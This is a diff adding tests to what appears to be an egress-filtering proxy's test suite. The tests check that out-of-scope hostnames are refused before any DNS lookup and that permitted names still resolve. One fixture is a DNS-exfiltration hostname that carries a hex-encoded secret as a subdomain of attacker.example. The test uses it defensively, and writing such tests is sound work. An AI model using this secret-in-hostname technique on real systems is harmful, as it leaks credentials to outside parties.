@@ -332,3 +332,38 @@ def test_request_framing_is_strict(services, proxy_for, raw, status):
     p = proxy_for(_dev(allowed.port), _resolver({"fixture.test": ["127.0.0.1"]}))
     assert _status(_send(p, raw.replace(b"{p}", str(allowed.port).encode()))) == status
     assert allowed.hits == 0
+
+
+# ---- review SR-03: no DNS lookup for a name the scope refuses ------------------------------------------------
+def test_out_of_scope_names_are_refused_before_any_dns_lookup(proxy_for):
+    asked = []
+
+    async def resolve(host, port):
+        asked.append(host)
+        return ["93.184.216.34"]
+    p = proxy_for(EgressPolicy(scope=("app.example",), third_party="block", production=True), resolve)
+    leak = "70772d736563726574.attacker.example"          # a page can build a name from a secret
+    r = _send(p, f"CONNECT {leak}:443 HTTP/1.1\r\n\r\n".encode())
+    assert _status(r) == 403 and b"X-WebCheck-Egress: refused" in r
+    r = _send(p, f"GET http://{leak}/ HTTP/1.1\r\nHost: {leak}\r\n\r\n".encode())
+    assert _status(r) == 403
+    assert asked == [], asked                             # the name never reached a resolver
+    assert [e["reason"] for e in p.summary()["events"]] == ["outside the authorised scope"] * 2
+
+
+def test_in_scope_and_public_third_party_names_are_still_resolved(proxy_for):
+    asked = []
+
+    async def resolve(host, port):
+        asked.append(host)
+        return ["93.184.216.34"]
+    p = proxy_for(EgressPolicy(scope=("app.example",), third_party="block", production=True), resolve)
+    _send(p, b"CONNECT app.example:443 HTTP/1.1\r\n\r\n", read=False)
+    q = proxy_for(EgressPolicy(scope=("app.example",), third_party="public", production=True), resolve)
+    _send(q, b"CONNECT cdn.example:443 HTTP/1.1\r\n\r\n", read=False)
+    import time
+    for _ in range(50):
+        if {"app.example", "cdn.example"} <= set(asked):
+            break
+        time.sleep(0.05)
+    assert {"app.example", "cdn.example"} <= set(asked), asked
